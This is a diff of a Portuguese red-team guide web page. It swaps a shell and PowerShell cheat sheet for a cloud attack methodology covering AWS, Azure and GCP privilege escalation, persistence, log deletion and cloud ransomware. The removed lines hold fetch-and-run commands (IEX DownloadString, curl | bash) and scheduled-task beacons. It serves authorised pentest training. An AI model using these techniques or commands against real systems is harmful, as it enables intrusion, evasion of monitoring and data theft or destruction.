@@ -323,615 +323,208 @@ body {
         <td>Entra ID (ex-Azure AD) identidade é produto separado e mais explorado</td>
         <td>IAM hierárquico (org/folder/project) + service accounts</td>
     </tr>
-    
+    <tr>
+        <td>Abuso clássico</td>
+        <td>iam:PassRole, CreatePolicyVersion, AssumeRole chain</td>
+        <td>Role assignment write, service principal, consent grant, managed identity</td>
+        <td>setIamPolicy, iam.serviceAccountKeys.create, actAs</td>
+    </tr>
+    <tr>
+        <td>Endpoint de metadata</td>
+        <td>IMDS 169.254.169.254 (v1/v2)</td>
+        <td>IMDS 169.254.169.254 com token</td>
+        <td>metadata server + token OAuth</td>
+    </tr>
+    <tr>
+        <td>Maturidade de logging</td>
+        <td>CloudTrail + GuardDuty (bom, se ligado)</td>
+        <td>Sign-in/audit logs + Defender for Cloud</td>
+        <td>Audit logs + SCC (mais fraco por padrão)</td>
+    </tr>
+    <tr>
+        <td>Peculiaridade</td>
+        <td>SCP/Organizations, bucket policies</td>
+        <td>Híbrido com AD on-prem, Conditional Access, PIM</td>
+        <td>Domain-wide delegation, chaves de SA em JSON</td>
+    </tr>
   </table>
- 
+  <p style="text-align: justify;">A Azure é a mais "atacável" por identidade porque o Entra ID é um IdP de verdade, com phishing de consentimento, device code flow e federação. O GCP é a mais permissiva por padrão e a com menos ferramental maduro — o que, para você, significa menos gente olhando. A AWS tem o ecossistema de ferramentas mais rico e a documentação de IAM mais granular, o que é faca de dois gumes: mais caminhos de escalação documentados e mais gente auditando.</p> 
+</section>
+
+<section id="quatro"> 
+  <h2>4. Reconhecimento</h2>
+   <p style="text-align: justify;">Aqui é quase 100% passivo e sem autenticação.</p>
+  <ul>
+    <li style="text-align: justify;">Vazamento de credenciais: dorking no GitHub (AKIA, ASIA, -----BEGIN PRIVATE KEY-----, client_secret), TruffleHog, Gitleaks, histórico de commits, gists, pastebin, pacotes npm/PyPI com .aws/credentials embutido.</li>
+    <li style="text-align: justify;">Enumerar storage: brute force de nomes de bucket S3, container Blob e bucket GCS. cloud_enum, GCPBucketBrute, S3Scanner. Bucket público de leitura já é achado.</li>
+    <li style="text-align: justify;">Descoberta de tenant Azure: login.microsoftonline.com/getuserrealm.srf?login=user@dominio, common/oauth2/token com resource=graph devolve o tenant_id. Depois, openid-configuration confirma federação e tipos de auth.</li>
+    <li style="text-align: justify;">Descoberta de account ID AWS: via chaves parciais, mensagens de erro de bucket policy, roles públicas, endpoints de API.</li>
+    <li style="text-align: justify;">Subdomain takeover em CNAME órfão para S3/Blob/CloudFront, clássico e ainda rende.</li>
+    <li style="text-align: justify;">Faixas de IP do provedor para saber onde o cliente hospeda e onde não.</li>
+  </ul>
 </section>
 
 <section id="cinco"> 
-  <h2>5. Usuários e grupos</h2>
-  <h3>Bash</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">$ </span>whoami; id; groups</span>
-    <span class="variable">$ </span>cat /etc/passwd; cat /etc/group</span>
-    <span class="variable">$ </span>sudo useradd -m -s /bin/bash operador</span>
-    <span class="variable">$ </span>sudo usermod -aG sudo operador</span>  
-    <span class="variable">$ </span>sudo userdel -r operador</span>
-    <span class="variable">$ </span>getent group sudo</span>
-    <span class="variable">$ </span>last; lastlog            # sessões e logins</span>
-  </code></pre>
-  </div>
-
-  <h3>cmd</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">> </span>whoami /all</span>
-    <span class="variable">> </span>net user</span>
-    <span class="variable">> </span>net localgroup</span>
-    <span class="variable">> </span>net user operador P@ssw0rd /add</span>
-    <span class="variable">> </span>net localgroup administrators operador /add</span>
-    <span class="variable">> </span>net user operador /delete</span>
-    <span class="variable">> </span>et group "Domain Admins" /domain</span>
-    <span class="variable">> </span>quser                     :: sessões ativas</span>
-  </code></pre>
-  </div>
-
-  <h3>PowerShell</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">PS> </span>whoami; whoami /priv</span>
-    <span class="variable">PS> </span>Get-LocalUser</span>
-    <span class="variable">PS> </span>Get-LocalGroup</span>
-    <span class="variable">PS> </span>New-LocalUser -Name operador -Password (ConvertTo-SecureString 'P@ss' -AsPlainText -Force)</span>
-    <span class="variable">PS> </span>Add-LocalGroupMember -Group Administrators -Member operador</span>
-    <span class="variable">PS> </span>Remove-LocalUser operador</span>
-    <span class="variable">PS> </span>Get-ADUser -Filter * -Properties * | Select Name,Enabled,LastLogonDate   # domínio</span>
-  </code></pre>
-  </div>
-  <p style="text-align: justify;">Objetivo real: descobrir quem tem o quê. whoami /priv, whoami /groups e net localgroup administrators revelam privilégios que guiam a escalada.</p>
+  <h2>5. Acesso inicial</h2>
+   <p style="text-align: justify;">Os vetores que realmente funcionam em engajamento real, em ordem de frequência:</p>
+  <ul>
+    <li style="text-align: justify;">Segredo vazado (repo, CI, imagem Docker, .env, backup público): É o número um, com folga.</li>
+    <li style="text-align: justify;">SSRF para o metadata service: aplicação na nuvem que faz fetch de URL arbitrária vira credencial de role da instância. IMDSv2 com hop limit mitigou, mas ainda aparece.</li>
+    <li style="text-align: justify;">Phishing de identidade: device code flow (o usuário autoriza o atacante sem senha), consent grant ilícito (app malicioso recebe permissão OAuth em nome da vítima), MFA fatigue, password spray contra Entra.</li>
+    <li style="text-align: justify;">Federação mal configurada: trust de SAML/OIDC apontando para IdP que você controla, GitHub Actions OIDC com sub wildcard, role confiando em qualquer conta.</li>
+    <li style="text-align: justify;">Serviço de gestão exposto: Kubernetes API sem auth, Jenkins, Argo CD, painel de Vault, console de CI.</li>
+    <li style="text-align: justify;">Integração de terceiro: token de fornecedor com acesso amplo, webhook, service account compartilhada.</li>
+  </ul>
 </section>
-
+  
 <section id="seis"> 
-  <h2>6. Processos: listar e encerrar</h2>
-  <h3>Bash</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">$ </span>ps aux --sort=-%mem | head</span>
-    <span class="variable">$ </span>ps -ef | grep sshd</span>
-    <span class="variable">$ </span>top -b -n1</span>
-    <span class="variable">$ </span>pgrep -a nginx</span>  
-    <span class="variable">$ </span>kill 1337              # SIGTERM</span>
-    <span class="variable">$ </span>kill -9 1337           # SIGKILL</span>
-    <span class="variable">$ </span>pkill -f "python3 serve"</span>
-  </code></pre>
-  </div>
-
-  <h3>cmd</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">> </span>tasklist</span>
-    <span class="variable">> </span>tasklist /svc /fi "imagename eq svchost.exe"</span>
-    <span class="variable">> </span>wmic process get name,processid,commandline</span>
-    <span class="variable">> </span>taskkill /PID 1337 /F</span>
-    <span class="variable">> </span>taskkill /IM notepad.exe /F</span>
-  </code></pre>
-  </div>
-
-  <h3>PowerShell</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">PS> </span>Get-Process | Sort-Object CPU -Descending | Select -First 10</span>
-    <span class="variable">PS> </span>Get-CimInstance Win32_Process | Select Name,ProcessId,CommandLine</span>
-    <span class="variable">PS> </span>Stop-Process -Id 1337 -Force</span>
-    <span class="variable">PS> </span>Stop-Process -Name notepad</span>
-  </code></pre>
-  </div>
-  <p style="text-align: justify;">Detalhe crítico: Get-CimInstance Win32_Process e wmic process revelam a linha de comando completa, ótimo para identificar AV, EDR, agentes de backup e serviços internos.</p>
+  <h2>6. Enumeração pós-autenticação</h2>
+   <p style="text-align: justify;">Primeira regra: saiba quem você é e o que pode fazer, antes de tocar em qualquer coisa.</p>
+  <ul>
+    <li style="text-align: justify;">AWS: sts get-caller-identity, enumerate-iam, CloudFox, Pacu, PMapper (grafo de escalação), CloudSplaining (políticas com excesso de permissão).</li>
+    <li style="text-align: justify;">Azure: az account show, ROADtools (dump do diretório), AzureHound → BloodHound (caminhos de ataque em grafo), GraphRunner, MicroBurst.</li>
+    <li style="text-align: justify;">GCP: gcloud auth list, gcloud projects list, gcloud asset search-all-resources, gcp_enum.</li>
+  </ul>
+  <p style="text-align: justify;">Depois: Secrets Manager, Key Vault, Secret Manager, variáveis de ambiente de Lambda/Function, metadados de ECS task, parâmetros SSM. Muito engajamento termina aqui, porque o segredo do próximo salto está guardado num cofre que a role atual pode ler.</p>
 </section>
 
 <section id="sete"> 
-  <h2>7. Rede: interfaces, IPs, portas e serviços</h2>
-  <h3>Bash</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">$ </span>ip -br a</span>
-    <span class="variable">$ </span>ip route; ip neigh</span>
-    <span class="variable">$ </span>ss -tulpn                    # portas em escuta (moderno)</span>
-    <span class="variable">$ </span>netstat -tulpn               # legado</span>
-    <span class="variable">$ </span>ss -tanp | grep ESTAB</span>
-    <span class="variable">$ </span>arp -a</span>
-    <span class="variable">$ </span>cat /etc/resolv.conf</span>
-    <span class="variable">$ </span>iptables -L -n -v            # regras de firewall</span>
-  </code></pre>
-  </div>
-
-  <h3>cmd</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">> </span>ipconfig /all</span>
-    <span class="variable">> </span>ipconfig /displaydns</span>
-    <span class="variable">> </span>route print</span>
-    <span class="variable">> </span>arp -a</span>
-    <span class="variable">> </span>netstat -ano</span>
-    <span class="variable">> </span>netstat -ano | findstr LISTENING</span>
-    <span class="variable">> </span>netsh advfirewall show allprofiles</span>
-  </code></pre>
-  </div>
-
-  <h3>PowerShell</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">PS> </span>Get-NetIPConfiguration</span>
-    <span class="variable">PS> </span>Get-NetIPAddress -AddressFamily IPv4</span>
-    <span class="variable">PS> </span>Get-NetTCPConnection -State Listen | Select LocalAddress,LocalPort,OwningProcess</span>
-    <span class="variable">PS> </span>Get-NetRoute</span>
-    <span class="variable">PS> </span>Get-NetFirewallProfile</span>
-    <span class="variable">PS> </span>Resolve-DnsName host.interno</span>
-  </code></pre>
-  </div>
-  <p style="text-align: justify;">Correlação: LocalPort + OwningProcess + Get-Process identifica qual serviço está exposto. Em alvos com EDR, o listener pode ser o próprio sensor, vale mapear antes de atacar.</p>
+  <h2>7. Escalação de privilégio</h2>
+  <p style="text-align: justify;">Essa é a parte em que o conhecimento de IAM vale mais que qualquer exploit.</p>
+  <h3>AWS os caminhos clássicos:</h3>
+  <ul>
+    <li style="text-align: justify;">iam:CreatePolicyVersion com --set-as-default (sobrescreve a própria política).</li>
+    <li style="text-align: justify;">iam:PassRole + lambda:CreateFunction/ec2:RunInstances/glue:CreateDevEndpoint (você passa uma role mais poderosa para um recurso que controla).</li>
+    <li style="text-align: justify;">sts:AssumeRole encadeado por trust policy frouxa ("Principal": {"AWS": "*"} ou conta inteira).</li>
+    <li style="text-align: justify;">ssm:SendCommand em instância com role melhor.</li>
+    <li style="text-align: justify;">iam:UpdateAssumeRolePolicy, iam:AttachUserPolicy, iam:CreateAccessKey.</li>
+  </ul>
+  <h3>Azure o eixo é o Entra ID:</h3>
+  <ul>
+    <li style="text-align: justify;">Microsoft.Authorization/roleAssignments/write no escopo certo = você se dá Owner.</li>
+    <li style="text-align: justify;">Adicionar credencial a service principal/app registration existente.</li>
+    <li style="text-align: justify;">Abusar de managed identity acessível (VM, Function, AKS kubelet identity).</li>
+    <li style="text-align: justify;">Elevar via PIM quando elegível, ou via custom role definition.</li>
+    <li style="text-align: justify;">Deployment ARM com template aninhado rodando como identidade de deployment.</li>
+  </ul>
+  <h3>GCP:</h3>
+  <ul>
+    <li style="text-align: justify;">iam.serviceAccounts.actAs + deploy de Cloud Function/Compute com SA poderosa.</li>
+    <li style="text-align: justify;">iam.serviceAccountKeys.create chave permanente, persistência imediata.</li>
+    <li style="text-align: justify;">setIamPolicy em projeto/pasta.</li>
+    <li style="text-align: justify;">compute.instances.setMetadata para injetar chave SSH.</li>
+  </ul>
+  <p style="text-align: justify;">Ferramentas como PMapper e BloodHound existem justamente porque esses caminhos são grafos: A pode virar B que pode virar C. Você não decora, você mapeia.</p>
 </section>
-
+ 
 <section id="oito"> 
-  <h2>8. Tarefas agendadas (persistência)</h2>
-  <h3>Bash (cron e systemd)</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">$ </span>crontab -l</span>
-    <span class="variable">$ </span>echo '*/5 * * * * /tmp/beacon.sh' | crontab -</span>
-    <span class="variable">$ </span>ls -la /etc/cron.* /var/spool/cron/crontabs</span>
-    <span class="variable">$ </span>systemctl list-timers --all</span>
-    <span class="variable">$ </span>cat /etc/systemd/system/backup.timer</span>
-  </code></pre>
-  </div>
-
-  <h3>cmd (schtasks)</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">> </span>schtasks /query /fo LIST /v</span>
-    <span class="variable">> </span>schtasks /create /tn "Updater" /tr "C:\Temp\b.exe" /sc minute /mo 5 /ru SYSTEM</span>
-    <span class="variable">> </span>schtasks /delete /tn "Updater" /f</span>
-    <span class="variable">> </span>at 23:00 /every:M,T,W,Th,F "C:\Temp\b.exe"   :: legado</span>
-  </code></pre>
-  </div>
-
-  <h3>PowerShell</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">PS> </span>Get-ScheduledTask | Select TaskName,State</span>
-    <span class="variable">PS> </span>$a = New-ScheduledTaskAction -Execute 'C:\Temp\b.exe'</span>
-    <span class="variable">PS> </span>$t = New-ScheduledTaskTrigger -Once -At (Get-Date).AddMinutes(5) -RepetitionInterval (New-TimeSpan -Minutes 5)</span>
-    <span class="variable">PS> </span>Register-ScheduledTask -TaskName 'Updater' -Action $a -Trigger $t -User SYSTEM</span>
-    <span class="variable">PS> </span>Unregister-ScheduledTask -TaskName 'Updater' -Confirm:$false</span>
-  </code></pre>
-  </div>
+  <h2>8. Movimento lateral</h2>
+  <p style="text-align: justify;">Em nuvem, lateral quase sempre é cross-account ou cross-tenant, não subnet.</p>
+  <ul>
+    <li style="text-align: justify;">Trust relationships entre roles (conta de CI, conta de auditoria, conta de fornecedor).</li>
+    <li style="text-align: justify;">Resource policies: bucket policy, KMS key policy, SQS/SNS policy, shared AMI/imagem, snapshot compartilhado.</li>
+    <li style="text-align: justify;">Azure: management groups, subscriptions irmãs, convidados B2B, identidade híbrida → pivô para o Active Directory on-prem (o ponto mais subestimado: nuvem comprometida vira floresta comprometida via Entra Connect).</li>
+    <li style="text-align: justify;">GCP: impersonação de SA entre projetos, shared VPC, service account com acesso a folder.</li>
+  </ul>
 </section>
 
 <section id="nove"> 
-  <h2>9. Enumeração interna do sistema</h2>
-  <p style="text-align: justify;">Objetivo: mapear SO, patch level, AV, software e arquivos sensíveis antes de agir.</p>
-  <h3>Bash</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">$ </span>uname -a; cat /etc/os-release; hostnamectl</span>
-    <span class="variable">$ </span>cat /proc/version; lscpu; free -h; df -h</span>
-    <span class="variable">$ </span>lsb_release -a</span>
-    <span class="variable">$ </span>dpkg -l | grep -iE 'av|defender|clamav'     # AV/software</span>
-    <span class="variable">$ </span>find / -perm -4000 -type f 2>/dev/null      # SUID (escalada)</span>
-    <span class="variable">$ </span>cat ~/.bash_history; cat /etc/hosts</span>
-    <span class="variable">$ </span>env; sudo -l</span>
-    <span class="variable">$ </span>ls -la /etc/ssh; cat /etc/sudoers.d/*</span>
-  </code></pre>
-  </div>
-
-  <h3>cmd</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">> </span>systeminfo</span>
-    <span class="variable">> </span>hostname; ver; wmic os get caption,version,buildnumber</span>
-    <span class="variable">> </span>wmic product get name,version</span>
-    <span class="variable">> </span>wmic qfe list brief</span>
-    <span class="variable">> </span>wmic /namespace:\\root\securitycenter2 path antivirusproduct get displayname</span>
-    <span class="variable">> </span>dir /a /s C:\Users\Public 2>nul</span>
-    <span class="variable">> </span>reg query "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall" /s</span>
-    <span class="variable">> </span>set</span>
-  </code></pre>
-  </div>
-
-  <h3>PowerShell</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">PS> </span>Get-ComputerInfo</span>
-    <span class="variable">PS> </span>Get-CimInstance Win32_OperatingSystem | Select Caption,Version,BuildNumber</span>
-    <span class="variable">PS> </span>Get-CimInstance Win32_QuickFixEngineering</span>
-    <span class="variable">PS> </span>Get-CimInstance -Namespace root/SecurityCenter2 -ClassName AntivirusProduct</span>
-    <span class="variable">PS> </span>Get-MpComputerStatus          # status do Defender</span>
-    <span class="variable">PS> </span>Get-ChildItem $env:APPDATA, $env:USERPROFILE -Force -Recurse -ErrorAction SilentlyContinue</span>
-    <span class="variable">PS> </span>Get-ChildItem Env:</span>
-    <span class="variable">PS> </span>Test-Path C:\Windows\System32\wbem\WMIC.exe   # ferramentas disponíveis</span>
-  </code></pre>
-  </div>
-  <p style="text-align: justify;">Enumeração é leitura, não ataque. Quanto mais você conhece o terreno, menos ruído precisa gerar depois.</p>
+  <h2>9. Persistência</h2>
+  <p style="text-align: justify;">Persistência em nuvem é silenciosa e sobrevive a rebuild de máquina:</p>
+  <ul>
+    <li style="text-align: justify;">Chave de acesso extra em usuário existente, ou usuário novo com nome plausível.</li>
+    <li style="text-align: justify;">Modificar trust policy de role legítima para incluir seu principal.</li>
+    <li style="text-align: justify;">Lambda/Cloud Function com trigger agendado (EventBridge, Timer) que revalida acesso.</li>
+    <li style="text-align: justify;">App registration + credencial + consent grant (Azure).</li>
+    <li style="text-align: justify;">Federated identity credential apontando para IdP seu.</li>
+    <li style="text-align: justify;">Chave de service account (GCP).</li>
+    <li style="text-align: justify;">Alterar org policy / SCP para afrouxar restrição.</li>
+  </ul>
 </section>
-
+  
 <section id="dez"> 
-  <h2>10. Enumeração de rede (ping sweep)</h2>
-  <h3>Bash: varredura em paralelo</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">$ </span>for i in $(seq 1 254); do ping -c1 -W1 192.168.0.$i >/dev/null 2>&1 && echo "192.168.0.$i UP" & done; wait | grep UP</span>
-  </code></pre>
-  </div>
-
-  <h3>cmd</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">> </span>for /L %i in (1,1,254) do @ping -n 1 -w 200 192.168.2.%i | find "TTL=" && echo 192.168.2.%i UP</span>
-  </code></pre>
-  </div>
-
-  <h3>PowerShell</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">PS> </span>1..254 | ForEach-Object { if (Test-Connection "192.168.2.$_" -Count 1 -Quiet -ErrorAction SilentlyContinue) { "192.168.2.$_ UP" } }</span>
-  </code></pre>
-  </div>
-  <p style="text-align: justify;">Prefira o nmap -sn 192.168.0.0/24 quando disponível, faz ARP/ICMP/UDP simultâneo e é muito mais confiável. O ping sweep manual serve para quando você só tem shell.</p>
+  <h2>10. Evasão de defesa</h2>
+  <p style="text-align: justify;">O que o blue team tem de melhor é log. Então o alvo é o log.</p>
+  <ul>
+    <li style="text-align: justify;">cloudtrail:StopLogging, DeleteTrail, remover data events, desligar GuardDuty/Security Hub.</li>
+    <li style="text-align: justify;">Azure: apagar diagnostic settings, desligar export de sign-in logs, mexer em Defender for Cloud.</li>
+    <li style="text-align: justify;">GCP: deletar log sink, usar projeto sem audit log.</li>
+    <li style="text-align: justify;">Viver de API legítima (living off the cloud): GetSecretValue, ListBuckets, AssumeRole. Nada disso é "malicioso" isoladamente.</li>
+    <li style="text-align: justify;">Ruído: nomes de sessão genéricos, user-agent de SDK oficial, operar em regiões sem monitoramento.</li>
+    <li style="text-align: justify;">Regra de ouro: o que não é logado não é detectado. Mapear cobertura de log é tarefa de recon, não de evasão.</li>
+  </ul>
 </section>
 
 <section id="onze"> 
-  <h2>11. Enumeração de host (portas abertas)</h2>
-  <h3>Bash: com /dev/tcp (sem ferramentas)</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">$ </span>for p in 22 80 443 445 3389; do</span>
-    <span class="variable">  </span>  (echo >/dev/tcp/192.168.0.10/$p) 2>/dev/null && echo "porta $p aberta"</span>
-    <span class="variable">  </span>done</span>
-  </code></pre>
-  </div>
-
-  <h3>cmd</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">> </span>for %p in (21 22 80 443 445 3389) do @powershell -c "if((New-Object Net.Sockets.TcpClient).ConnectAsync('192.168.0.10',%p).Wait(500)){echo %p}"</span>
-  </code></pre>
-  </div>
-
-  <h3>PowerShell: Test-NetConnection</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">PS> </span>21,22,80,443,445,3389 | ForEach-Object {</span>
-    <span class="variable">    </span>  if ((Test-NetConnection 192.168.0.10 -Port $_ -WarningAction SilentlyContinue).TcpTestSucceeded) {</span>
-    <span class="variable">    </span>    "porta $_ aberta"</span>
-    <span class="variable">    </span>  }</span>
-    <span class="variable">    </span>}</span>
-  </code></pre>
-  </div>
-  <p style="text-align: justify;">Ou:</p>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable">PS> </span>21,22,80,443,445,3389 | ForEach-Object {if ((Test-NetConnection 192.168.0.10 -Port $_ -WarningAction SilentlyContinue).TcpTestSucceeded) {"porta $_ aberta"}}</span>
-  </code></pre>
-  </div>
-  <p style="text-align: justify;">Para 65535 portas, um loop de shell é lento, use o script completo da seção final ou o nmap -p- --min-rate 2000.</p>
+  <h2>11. Impacto</h2>
+  <ul>
+    <li style="text-align: justify;">Exfiltração de storage, snapshot de RDS/EBS compartilhado publicamente, dump de banco.</li>
+    <li style="text-align: justify;">KMS: criar grant, ou remover acesso da key policy (efetivamente sequestra o dado).</li>
+    <li style="text-align: justify;">Ransomware em nuvem: deletar versões de objeto, remover Object Lock, sobrescrever com criptografia própria.</li>
+    <li style="text-align: justify;">Hijack de recurso: mineração, envio de e-mail em massa (SES), abuso de cota.</li>
+    <li style="text-align: justify;">Destruição de confiança: derrubar pipeline, quebrar role de deployment.</li>
+  </ul>
 </section>
 
 <section id="doze"> 
-  <h2>12. Download de arquivos via terminal</h2>
-  <table class="lab-table">
-    <tr>
-        <th>Ferramenta</th>
-        <th>Comando</th>
-    </tr>
-    <tr>
-        <td>curl</td>
-        <td>curl -o saida http://host/arq</td>
-    </tr>
-    <tr>
-        <td>wget</td>
-        <td>wget -O saida http://host/arq</td>
-    </tr>
-    <tr>
-        <td>certutil</td>
-        <td>certutil -urlcache -split -f http://host/arq C:\Temp\arq</td>
-    </tr>
-    <tr>
-        <td>bitsadmin</td>
-        <td>bitsadmin /transfer job /download /priority high http://host/arq C:\Temp\arq</td>
-    </tr>
-    <tr>
-        <td>iwr (PSH)</td>
-        <td>Invoke-WebRequest http://host/arq -OutFile C:\Temp\arq</td>
-    </tr>
-  </table>
-  <p style="text-align: justify;">Detalhes que importam:</p>
+  <h2>12. Container, serverless e Kubernetes</h2>
+  <p style="text-align: justify;">Superfície própria, e muito mal coberta:</p>
   <ul>
-    <li style="text-align: justify;">certutil e bitsadmin são LOLBins (binários legítimos assinados), ótimos para contornar políticas;</li>
-    <li style="text-align: justify;">bitsadmin é assíncrono e persiste em reinício; certutil é rápido e universal;</li>
-    <li style="text-align: justify;">Para execução em memória: IEX (New-Object Net.WebClient).DownloadString('http://host/p.ps1'); e</li>
-    <li style="text-align: justify;">Bash: curl -sL http://host/arq | bash executa sem salvar. wget -qO- ... | bash é o equivalente.</li>
+    <li style="text-align: justify;">Registry poisoning (ECR/GCR/ACR) — imagem legítima com backdoor, puxada por pipeline.</li>
+    <li style="text-align: justify;">Token de service account do K8s montado no pod, kubelet exposto, hostPath, escape para o node.</li>
+    <li style="text-align: justify;">IRSA (AWS) e Workload Identity (GCP) transformam pod comprometido em credencial de nuvem.</li>
+    <li style="text-align: justify;">Lambda layer maliciosa, injeção em cold start, env var com segredo.</li>
   </ul>
 </section>
 
 <section id="treze"> 
-  <h2>13. Scripts completos</h2>
-  <h3>13.1 Bash: Enumeração local</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable"></span>#!/usr/bin/env bash</span>
-    <span class="variable"></span># enum_local.sh — enumeração rápida de host Linux</span>
-    <span class="variable"></span>set -u</span>
-    <span class="variable"> </span> </span>
-    <span class="variable"></span>echo "=== HOSTNAME ==="; hostname; cat /etc/hostname 2>/dev/null</span>
-    <span class="variable"></span>echo "=== SO / KERNEL ==="; uname -a; cat /etc/os-release 2>/dev/null; cat /proc/version</span>
-    <span class="variable"></span>echo "=== ARQUITETURA / CPU ==="; uname -m; lscpu 2>/dev/null | grep -E 'Architecture|Model name|^CPU\(s\)'</span>
-    <span class="variable"></span>echo "=== USUARIO ATUAL ==="; whoami; id; groups</span>
-    <span class="variable"></span>echo "=== USUARIOS LOCAIS ==="; cut -d: -f1,3,7 /etc/passwd</span>
-    <span class="variable"></span>echo "=== GRUPOS ==="; cat /etc/group</span>
-    <span class="variable"></span>echo "=== SUDO ==="; sudo -n -l 2>/dev/null || echo "(sem sudo)"</span>
-    <span class="variable"></span>echo "=== INTERFACES ==="; ip -br a 2>/dev/null || ifconfig -a</span>
-    <span class="variable"></span>echo "=== IPs ==="; ip -4 -o addr 2>/dev/null | awk '{print $2, $4}'</span>
-    <span class="variable"></span>echo "=== ROTAS ==="; ip route 2>/dev/null</span>
-    <span class="variable"></span>echo "=== PORTAS EM ESCUTA ==="</span>
-    <span class="variable"></span>(ss -tulpn 2>/dev/null || netstat -tulpn 2>/dev/null) | grep -E 'LISTEN|UNCONN'</span>
-    <span class="variable"></span>echo "=== SUID ==="; find / -perm -4000 -type f 2>/dev/null | head -50</span>
-    <span class="variable"></span>echo "=== CRON ==="; crontab -l 2>/dev/null; ls -la /etc/cron.* 2>/dev/null</span>
-    <span class="variable"></span>echo "=== HISTORICO ==="; tail -n 30 ~/.bash_history 2>/dev/null</span>
-    <span class="variable"></span>echo "=== FIM ==="</span>
-  </code></pre>
-  </div>
-  <p style="text-align: justify;">Download: https://raw.githubusercontent.com/smithbraz/scripts/refs/heads/main/bash/enum_local.sh</p>
-  <p style="text-align: justify;">Uso: chmod +x enum_local.sh && ./enum_local.sh | tee /tmp/enum.txt</p>
-  <div class="linha"></div>
+  <h2>13. O outro lado: você precisa conhecer a detecção</h2>
+  <p style="text-align: justify;">Red team sênior não entrega "comprometi". Entrega caminho + evidência + o que não foi detectado. Então saiba:</p>
+  <ul>
+    <li style="text-align: justify;">CloudTrail loga plano de controle, mas não data plane por padrão (S3 GetObject, por exemplo).</li>
+    <li style="text-align: justify;">GuardDuty tem findings específicos para AssumeRole anômalo, credential exfil, recon.</li>
+    <li style="text-align: justify;">Azure: sign-in logs, audit logs, Identity Protection, risk detections.</li>
+    <li style="text-align: justify;">GCP: Admin Activity vs Data Access logs e o segundo quase nunca está ligado.</li>
+  </ul>
+  <p style="text-align: justify;">AssumeRole chain com session name estranho é ouro para detecção. Um red team que entende isso ataca melhor e reporta melhor.</p>
+</section>
 
-  <h3>13.2 PowerShell: Enumeração local</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable"></span># enum_local.ps1 — enumeração de host Windows</span>
-    <span class="variable"></span>function Write-Section($t){ Write-Host "`n=== $t ===" -ForegroundColor Cyan }</span>
-    <span class="variable"> </span> </span>
-    <span class="variable"></span>Write-Section "COMPUTADOR"; hostname</span>
-    <span class="variable"></span>Write-Section "SO"</span>
-    <span class="variable"></span>Get-CimInstance Win32_OperatingSystem | Select Caption,Version,BuildNumber,OSArchitecture</span>
-    <span class="variable"></span>Write-Section "ARQUITETURA"; $env:PROCESSOR_ARCHITECTURE</span>
-    <span class="variable"></span>Write-Section "USUARIO ATUAL"; whoami; whoami /priv; whoami /groups</span>
-    <span class="variable"></span>Write-Section "USUARIOS LOCAIS"; Get-LocalUser | Select Name,Enabled,LastLogon</span>
-    <span class="variable"></span>Write-Section "GRUPOS LOCAIS"; Get-LocalGroup | Select Name</span>
-    <span class="variable"></span>Write-Section "ADMINISTRADORES"; Get-LocalGroupMember -Group Administrators -ErrorAction SilentlyContinue</span>
-    <span class="variable"></span>Write-Section "INTERFACES"</span>
-    <span class="variable"></span>Get-NetIPConfiguration | ForEach-Object { $_.InterfaceAlias; $_.IPv4Address.IPAddress }</span>
-    <span class="variable"></span>Write-Section "ROTAS"; Get-NetRoute | Select DestinationPrefix,NextHop,InterfaceAlias</span>
-    <span class="variable"></span>Write-Section "PORTAS ABERTAS"</span>
-    <span class="variable"></span>Get-NetTCPConnection -State Listen | Select LocalAddress,LocalPort,OwningProcess, @{n='Processo';e={(Get-Process -Id $_.OwningProcess -ErrorAction SilentlyContinue).Name}}</span>
-    <span class="variable"></span>Write-Section "AV"; Get-CimInstance -Namespace root/SecurityCenter2 -ClassName AntivirusProduct -ErrorAction SilentlyContinue | Select displayName</span>
-    <span class="variable"></span>Write-Section "PATCHES"; Get-CimInstance Win32_QuickFixEngineering | Select HotFixID,InstalledOn</span>
-    <span class="variable"></span>Write-Section "TAREFAS"; Get-ScheduledTask | Select TaskName,State</span>
-    <span class="variable"></span>Write-Section "FIM"</span>
-  </code></pre>
-  </div>
-  <p style="text-align: justify;">Download: https://raw.githubusercontent.com/smithbraz/scripts/refs/heads/main/powershell/enum_local.ps1</p>
-  <p style="text-align: justify;">Uso: powershell -ep bypass -File .\enum_local.ps1</p>
-  <div class="linha"></div>
+<section id="quatorze"> 
+  <h2>14. Metodologia e regras de engajamento</h2>
+  <ul>
+    <li style="text-align: justify;">Escopo explícito: contas, subscriptions, projetos, e o que é out of scope (a infra do provedor, contas de produção críticas).</li>
+    <li style="text-align: justify;">Comece read-only. Credencial de auditoria primeiro, escrita depois.</li>
+    <li style="text-align: justify;">Snapshot antes de mudar; nada de DeleteTrail sem aviso em prod.</li>
+    <li style="text-align: justify;">Exfiltre pouco, prove o acesso, documente o volume real.</li>
+    <li style="text-align: justify;">Cleanup obrigatório e checklist de persistência removida.</li>
+    <li style="text-align: justify;">Todo achado vira recomendação acionável, não só screenshot.</li>
+  </ul>
+</section>
 
-  <h3>13.3 Bash: Ping sweep com CIDR</h3>
-  <div class="code-box">
-  <pre><code>
